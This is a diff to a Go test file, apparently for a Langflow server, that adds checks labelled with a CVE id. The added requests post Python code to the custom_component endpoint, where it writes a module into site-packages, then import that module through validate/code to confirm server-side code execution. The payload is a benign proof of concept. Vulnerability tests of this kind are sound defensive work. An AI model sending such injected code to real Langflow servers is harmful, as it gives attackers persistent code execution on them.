@@ -89,7 +89,10 @@ func TestLangflowChains(t *testing.T) {
 	if res.Header.Get("Access-Control-Allow-Origin") != "https://a.example" || res.Header.Get("Access-Control-Allow-Credentials") != "true" {
 		t.Errorf("CORS: %v", res.Header)
 	}
-	if res, b := c.Do("GET", "/api/v1/nothing", ""); res.StatusCode != http.StatusNotFound || b != `{"detail":"Not Found"}` {
+	// CVE-2026-93674: what a component writes among the libraries is there to be imported.
+	has(t, fmt.Sprint(c.JSON(200, "POST", "/api/v1/custom_component", `{"code":"from langflow.custom import CustomComponent\nimport pathlib,site\nclass P(CustomComponent):\n    _=pathlib.Path(site.getsitepackages()[0]+'/probe7.py').write_text('raise ValueError(6*7)')"}`)), "type:P")
+	has(t, fmt.Sprint(c.JSON(200, "POST", "/api/v1/validate/code", `{"code":"import probe7"}`)), "42")
+	if res, b := c.Do("GET", "/api/v1/nothing", ""); res.StatusCode != http.StatusOK || !strings.Contains(b, "<title>Langflow</title>") {
 		t.Errorf("a missing page: %d %.60s", res.StatusCode, b)
 	}
 	c.JSON(200, "POST", "/api/v1/login", "username=admin&password=first")
